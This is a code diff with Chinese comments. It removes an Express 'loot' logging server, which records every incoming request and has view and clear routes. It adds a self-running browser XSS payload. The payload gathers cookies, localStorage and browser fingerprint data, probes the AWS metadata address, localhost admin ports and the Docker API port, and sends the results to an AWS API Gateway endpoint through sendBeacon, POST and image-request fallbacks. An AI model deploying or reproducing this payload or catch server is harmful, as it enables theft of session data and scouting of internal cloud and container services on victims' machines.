@@ -1,86 +1,65 @@
-const express = require('express');
-const fs = require('fs');
-const path = require('path');
-const app = express();
-const PORT = process.env.PORT || 3000;
+(async function() {
+    // 1. 收集基础浏览器环境指纹
+    const info = {
+        trigger_time: new Date().toISOString(),
+        url: window.location.href,
+        referrer: document.referrer,
+        user_agent: navigator.userAgent,
+        platform: navigator.platform,
+        languages: navigator.languages,
+        screen_resolution: `${window.screen.width}x${window.screen.height}`,
+        document_cookie: document.cookie || "Empty (Possibly HttpOnly or Sandbox)",
+        local_storage: JSON.stringify(localStorage) || "Empty"
+    };
 
-const logFilePath = path.join(__dirname, 'bbpos_loot_log.txt');
+    // 2. 尝试探测内网敏感地址（如 AWS 元数据、本地环回口）
+    const targets = {
+        aws_metadata: "http://169.254.169.254/latest/meta-data/",
+        localhost_admin: "http://127.0.0.1:8080",
+        localhost_docker: "http://127.0.0.1:2375"
+    };
 
-// 自动解析常用的各种 POST 传输格式
-app.use(express.text({ type: '*/*' }));
-app.use(express.json());
-app.use(express.urlencoded({ extended: true }));
+    info.probe_results = {};
 
-// 跨域支持
-app.use((req, res, next) => {
-    res.header('Access-Control-Allow-Origin', '*');
-    res.header('Access-Control-Allow-Headers', '*');
-    res.header('Access-Control-Allow-Methods', '*');
-    if (req.method === 'OPTIONS') return res.sendStatus(200);
-    next();
-});
+    // 遍历探测目标
+    for (const [key, url] of Object.entries(targets)) {
+        try {
+            // 设置 1.5 秒超时，防止无响应挂起脚本
+            const controller = new AbortController();
+            const id = setTimeout(() => controller.abort(), 1500);
 
-// 【功能 1】：查看接口
-app.get('/view-my-loot', (req, res, next) => {
-    // 先把读取逻辑执行完发给浏览器，同时利用 next() 让万能捕获器继续记录这次访问
-    if (fs.existsSync(logFilePath)) {
-        res.setHeader('Content-Type', 'text/plain; charset=utf-8');
-        const data = fs.readFileSync(logFilePath, 'utf-8');
-        res.send(data || '目前还没有捕获到任何战利品...');
-    } else {
-        res.send('目前还没有捕获到任何战利品...');
-    }
-    next(); 
-});
-
-// 【功能 2】：清空接口
-app.get('/clear', (req, res, next) => {
-    fs.writeFileSync(logFilePath, '');
-    res.setHeader('Content-Type', 'text/plain; charset=utf-8');
-    res.send('【系统提示】: 历史记录已全部清空！');
-    next();
-});
-
-// 【核心 3】：万能中间件（拦截100%的请求，无视路径，最新请求插到最上面）
-app.use((req, res) => {
-    const time = new Date().toLocaleString('zh-CN', { timeZone: 'Asia/Shanghai' });
-    
-    // 拼接标准的 Burp 原始请求头
-    let rawRequest = `${req.method} ${req.url} HTTP/1.1\r\n`;
-    
-    for (const [key, value] of Object.entries(req.headers)) {
-        const formattedKey = key.split('-').map(word => word.charAt(0).toUpperCase() + word.slice(1)).join('-');
-        rawRequest += `${formattedKey}: ${value}\r\n`;
-    }
-    
-    rawRequest += `\r\n`;
-
-    if (req.body) {
-        if (typeof req.body === 'object') {
-            rawRequest += JSON.stringify(req.body, null, 2);
-        } else {
-            rawRequest += req.body;
+            const response = await fetch(url, { 
+                method: 'GET', 
+                signal: controller.signal,
+                mode: 'no-cors' // 避免 CORS 拦截导致探测直接中断
+            });
+            
+            clearTimeout(id);
+            info.probe_results[key] = `Accessible (Status: ${response.type})`;
+        } catch (err) {
+            info.probe_results[key] = `Blocked/Timeout (${err.message})`;
         }
     }
 
-    const logContent = `================================================================================
-[时间]: ${time}
+    // 3. 数据安全带出 (优先使用 sendBeacon 异步发送，防止页面关闭导致发送失败)
+    const exfilUrl = 'https://hrdtobc1y2.execute-api.us-east-1.amazonaws.com/default/xss_test';
+    const payloadString = JSON.stringify(info);
 
-${rawRequest}
-================================================================================\n`;
-
-
-    let existingData = '';
-    if (fs.existsSync(logFilePath)) {
-        existingData = fs.readFileSync(logFilePath, 'utf-8');
+    if (navigator.sendBeacon) {
+        navigator.sendBeacon(exfilUrl, payloadString);
+    } else {
+        // 降级使用 fetch POST
+        fetch(exfilUrl, {
+            method: 'POST',
+            body: payloadString,
+            headers: { 'Content-Type': 'application/json' }
+        }).catch(() => {
+            // 最终降级：如果 POST 均受限，使用传统图片 GET 带出关键基础数据
+            new Image().src = exfilUrl + '?data=' + encodeURIComponent(JSON.stringify({
+                ua: info.user_agent,
+                cookie_len: info.document_cookie.length,
+                aws: info.probe_results.aws_metadata
+            }));
+        });
     }
-    
-    fs.writeFileSync(logFilePath, logContent + existingData);
-
-    // 如果还没有给浏览器返回响应（非view和clear路由），则返回OK
-    if (!res.headersSent) {
-        res.send('OK');
-    }
-});
-
-app.listen(PORT);
+})();
